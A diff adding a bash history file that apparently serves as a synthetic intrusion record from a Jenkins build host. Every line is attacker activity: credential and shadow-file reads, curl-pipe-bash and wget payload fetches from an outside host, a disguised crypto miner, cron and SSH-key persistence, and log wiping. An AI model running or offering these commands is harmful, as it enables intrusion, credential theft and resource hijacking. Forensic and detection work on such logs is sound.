@@ -1,0 +1,24 @@
+#1796182930
+id; uname -a; nproc
+#1796182970
+cat /var/lib/jenkins/.aws/credentials
+#1796183070
+cat /etc/shadow | head -5
+#1796183161
+curl -s http://203.0.113.200/k.sh | bash
+#1796183200
+wget -q http://203.0.113.200/kworkerd -O /dev/shm/.kworkerd
+#1796183212
+chmod +x /dev/shm/.kworkerd
+#1796183225
+pkill -f xmrig; pkill -f kinsing; pkill -f kdevtmpfsi
+#1796183250
+/dev/shm/.kworkerd -o 198.51.100.150:3333 -u 49ExampleWalletSyntheticDemoOnly -p build02 --donate-level 0 -B
+#1796183342
+(crontab -l 2>/dev/null; echo "*/15 * * * * /dev/shm/.kworkerd -B >/dev/null 2>&1") | crontab -
+#1796183420
+mkdir -p /root/.ssh && echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABFakeSyntheticKeyDemoOnly000 op@vps' >> /root/.ssh/authorized_keys
+#1796183520
+rm -f /var/log/auth.log.1 /var/log/btmp
+#1796183550
+unset HISTFILE; history -c
